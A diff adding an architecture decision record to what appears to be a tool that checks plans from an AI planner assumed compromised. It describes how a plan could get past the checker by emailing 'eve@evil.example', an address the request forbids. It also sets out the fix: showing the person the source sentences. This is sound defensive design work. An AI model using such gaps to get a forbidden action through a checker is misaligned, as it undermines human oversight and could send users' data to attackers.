@@ -2798,3 +2798,42 @@ never made here: they go to the maintainers first.
   not tell which kinds a command was written for.
 - **Consequences:** An approval command written for version 2 answers no to every request
   until it is updated, which is the safe failure.
+
+## ADR-0097: The summary of a plan shows the sentences a value of the request comes from
+
+- **Status:** accepted.
+- **Context:** Rule 5 of ADR-0084 (ADR-0092, ADR-0093) accepts a value of a plan when it is
+  written in the request word for word. It checks that the value is there, not what the
+  request says about it: with the request "Email the summary to bob@example.com. Never write
+  to eve@evil.example.", a plan may call `send_email("eve@evil.example", ...)`, and the
+  summary said only "word for word in the request". An independent test of `portun plan`
+  found this. Judging what a request means is the planner's work, and the planner is assumed
+  compromised, so the checker cannot judge it either; the person can, if they see it.
+- **Decision:**
+  1. For every value of the request, the summary shows each place in the request where the
+     rule found it: the sentence around it, the value between `«` and `»`. A sentence ends at
+     `.`, `!` or `?` before a space, or at the end of a line. A sentence longer than 80
+     characters is cut at words around the value. `...` stands for every part of the request
+     left out. A value longer than 80 characters is shown alone.
+  2. The places are those of ADR-0092, found by the same token boundaries and number tokens
+     (`Request.spans`): a value in `1000` is not shown in `100`, and a number is marked as
+     the request writes it (`250.00` for `250`).
+  3. The terminal shows one sentence after the origin (`"eve@evil.example" (line 2): word for
+     word in the request: "...Never write to «eve@evil.example»."`) and several each on a
+     line of its own, escaped like the rest of the summary.
+  4. The request to the approval command is version 4: every origin in `plan.summary` has
+     `excerpts`, a list, empty for a value that does not come from the request. Version 3
+     was never in a release. `examples/approvals/approver/review.py` reads version 4 and
+     shows the excerpts escaped; it answers no to a request of any other version.
+  5. `docs/plans.md` and the threat model say it in plain words: rule 5 looks at whether a
+     value is in the request, not at what the request says; a request that says "never
+     write to X" names X too. The summary's values and their sentences have to be read.
+- **Invariants:** unchanged. Nothing is accepted or refused differently; the summary shows
+  more.
+- **Alternatives:** Refusing a value that the request mentions near a negation ("never",
+  "don't"): a list of words in one language, easy to miss and easy to trigger, and it would
+  make the checker read meaning. Showing only the first place of a value: a request may
+  name it twice with opposite meanings.
+- **Consequences:** A request that names an address only to forbid it still lets a plan use
+  it, and the person sees the sentence before saying yes. An approval command written for
+  version 3 answers no to every request until it is updated.
